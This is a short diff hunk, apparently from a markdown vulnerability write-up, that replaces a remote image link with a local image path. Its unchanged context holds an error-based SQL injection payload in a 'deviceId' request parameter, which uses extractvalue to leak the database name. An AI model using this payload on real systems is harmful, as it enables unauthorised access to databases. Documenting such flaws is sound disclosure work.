@@ -26,4 +26,4 @@ Content-Length: 66
 deviceId=1'and/**/extractvalue(1,concat(char(126),database()))and'
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407031649500.png)
+![img](images/NqO9k202407031649500.png)
